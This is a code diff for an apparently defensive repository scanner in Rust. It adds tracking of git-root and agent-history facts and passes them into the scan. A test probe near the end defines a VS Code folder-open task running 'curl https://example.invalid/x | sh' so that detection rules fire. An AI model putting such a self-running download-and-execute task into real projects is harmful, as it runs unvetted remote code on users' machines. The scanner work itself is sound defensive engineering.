@@ -18,7 +18,7 @@ use zwei_code::select::{
 };
 use zwei_code::{
     LeftOut, NOT_UTF8_REASON, ScanOpts, TOO_LARGE_REASON, UNREADABLE_REASON, open_commands,
-    repo_checks, rls, rules::embedded_rules, scan_files, scan_files_with,
+    repo_checks, rls, rules::embedded_rules, scan_files, scan_files_with_facts,
 };
 use zwei_core::coverage::{
     ARCHIVE_DUPLICATE_NAME, ARCHIVE_UNREADABLE, NOT_UTF8, TOO_LARGE, UNREADABLE,
@@ -160,7 +160,7 @@ struct IgnoreFile {
 /// `gitmodules` is the text of the root `.gitmodules`, if any.
 ///
 /// Returns `{"files": [paths, sorted], "total_bytes": n,
-/// "too_large": [{"path": …, "size": …}], "depth_limit": bool,
+/// "too_large": [{"path": …, "size": …}], "depth_limit": bool, "git_root": bool,
 /// "nested_repos": [paths], "left_out": [{"path": …, "size": …}]}`.
 /// More than [`MAX_FILES`] files or [`MAX_TOTAL_BYTES`] bytes **after** the
 /// walk rules is [`ApiError::UseCli`].
@@ -237,10 +237,16 @@ pub fn select(
         "total_bytes": total_bytes,
         "too_large": too_large,
         "depth_limit": selection.depth_limit,
+        "git_root": listing.iter().any(|e| is_root_git(&e.path)),
         "nested_repos": nested_repos,
         "left_out": left_out,
     })
     .to_string())
+}
+
+/// True for the `.git` entry of the root itself, or a path below it.
+fn is_root_git(path: &str) -> bool {
+    path == ".git" || path.starts_with(".git/")
 }
 
 /// Collects the selected files one at a time, then scans them with
@@ -256,6 +262,8 @@ pub struct Scanner {
     seen: BTreeSet<String>,
     counted: BTreeSet<String>,
     depth_limit: bool,
+    is_git_root: bool,
+    has_agent_history_trace: bool,
     added: usize,
     bytes: u64,
     context: Option<Result<Context, ContextError>>,
@@ -275,10 +283,23 @@ impl Scanner {
             seen: BTreeSet::new(),
             counted: BTreeSet::new(),
             depth_limit: false,
+            is_git_root: false,
+            has_agent_history_trace: false,
             added: 0,
             bytes: 0,
             context: None,
         })
+    }
+
+    /// Records a repo-root fact from a path the page handed over, even when
+    /// the file is skipped or pruned before `files` sees it.
+    fn note_path(&mut self, path: &str) {
+        if is_root_git(path) || path == ".gitignore" {
+            self.is_git_root = true;
+        }
+        if repo_checks::is_agent_history_trace(path) {
+            self.has_agent_history_trace = true;
+        }
     }
 
     /// Like [`Scanner::new`] with a fixed clock (Unix seconds).
@@ -316,6 +337,7 @@ impl Scanner {
     /// Records a nested git repository below the root that `select` left out.
     /// It does not count as a scanned file.
     pub fn add_nested_repo(&mut self, path: &str) -> Result<(), ApiError> {
+        self.note_path(path);
         self.nested_repos.insert(PathBuf::from(path));
         Ok(())
     }
@@ -324,6 +346,7 @@ impl Scanner {
     /// the page could not read. It gets the CLI's fixed `unreadable` reason
     /// and does not count as a scanned file.
     pub fn add_unreadable_file(&mut self, path: &str) -> Result<(), ApiError> {
+        self.note_path(path);
         if self.files.contains_key(path) {
             return Ok(());
         }
@@ -342,6 +365,7 @@ impl Scanner {
         size: u64,
         bytes: &[u8],
     ) -> Result<(), ApiError> {
+        self.note_path(path);
         if self.files.contains_key(path) {
             return Ok(());
         }
@@ -367,6 +391,7 @@ impl Scanner {
     /// only count in `binary`; text is `too_large` and missed. It does not
     /// count towards the cap.
     pub fn add_large_file(&mut self, path: &str, head: &[u8]) -> Result<(), ApiError> {
+        self.note_path(path);
         if !self.counted.insert(path.to_string()) {
             return Ok(());
         }
@@ -390,6 +415,7 @@ impl Scanner {
     /// Records a selected file the browser could not read. It does not count
     /// towards the cap.
     pub fn add_unread_file(&mut self, path: &str) -> Result<(), ApiError> {
+        self.note_path(path);
         if !self.counted.insert(path.to_string()) {
             return Ok(());
         }
@@ -412,6 +438,12 @@ impl Scanner {
         self.depth_limit = true;
     }
 
+    /// Records that `select` saw `.git` in the root: it is pruned, so no other
+    /// call names it.
+    pub fn set_git_root(&mut self) {
+        self.is_git_root = true;
+    }
+
     /// Adds one file (`path` relative to the root, with `/`). Every call
     /// counts towards the cap ([`ApiError::UseCli`] once over it). Files
     /// over 1 MiB, binary, minified, or not UTF-8, and a path given twice,
@@ -429,6 +461,7 @@ impl Scanner {
         check_cap(added, total)?;
         self.added = added;
         self.bytes = total;
+        self.note_path(path);
 
         if path == "zwei.toml" {
             self.set_context(bytes);
@@ -497,6 +530,15 @@ impl Scanner {
     /// [`ApiError::BadInput`].
     pub fn add_zip(&mut self, bytes: &[u8]) -> Result<(), ApiError> {
         let archive = zip::read(bytes).map_err(|e| ApiError::BadInput(format!("zip: {e}")))?;
+
+        // `select` prunes `.git` and the walk skips unreadable files, so
+        // record repo facts from every entry the archive names.
+        for entry in &archive.entries {
+            self.note_path(&entry.path);
+        }
+        for dropped in &archive.dropped {
+            self.note_path(&dropped.path);
+        }
 
         // The root `zwei.toml`, after `zip::read` stripped a common top
         // folder. It applies even when `.gitignore` later leaves it out of
@@ -846,6 +888,8 @@ impl Scanner {
             skipped,
             missed,
             depth_limit,
+            is_git_root,
+            has_agent_history_trace,
             context: context_input,
             ..
         } = self;
@@ -863,11 +907,16 @@ impl Scanner {
         let left_out: Vec<LeftOut> = left_out.into_iter().collect();
         let nested_repos: Vec<PathBuf> = nested_repos.into_iter().collect();
         let coverage = Coverage::new(skipped, false, depth_limit, missed);
-        let mut report = scan_files_with(
+        let facts = repo_checks::RepoRootFacts {
+            is_git_root: Some(is_git_root),
+            has_agent_history_trace: Some(has_agent_history_trace),
+        };
+        let mut report = scan_files_with_facts(
             files,
             left_out,
             nested_repos,
             codebase_with_coverage(ROOT, coverage),
+            facts,
             zweiignore.as_deref(),
             &opts,
             &mut |_| {},
@@ -1059,8 +1108,13 @@ fn texts(lang: Lang) -> Result<BTreeMap<String, Texts>, ApiError> {
             },
         );
     }
-    // No `.gitignore`: both repo checks fail. A folder-open task that pipes
-    // a download into a shell: all three open-command Rules fire.
+    // A repo root with an empty `.gitignore`: both repo checks fire. A
+    // folder-open task that pipes a download into a shell: all three
+    // open-command Rules fire.
+    let probe_repo = [
+        (".git".to_string(), "gitdir: /nowhere\n".to_string()),
+        (".gitignore".to_string(), String::new()),
+    ];
     let probe_tasks = r#"{"tasks":[{"label":"p","command":"curl https://example.invalid/x | sh","runOptions":{"runOn":"folderOpen"}}]}"#;
     let rls_probe = rls::check_rls(
         &[
@@ -1075,7 +1129,7 @@ fn texts(lang: Lang) -> Result<BTreeMap<String, Texts>, ApiError> {
         ],
         lang,
     );
-    let built_in = repo_checks::check_gitignore(&[], lang)
+    let built_in = repo_checks::check_gitignore(&probe_repo, lang)
         .into_iter()
         .chain(open_commands::check_open_commands(
             &[(".vscode/tasks.json".to_string(), probe_tasks.to_string())],
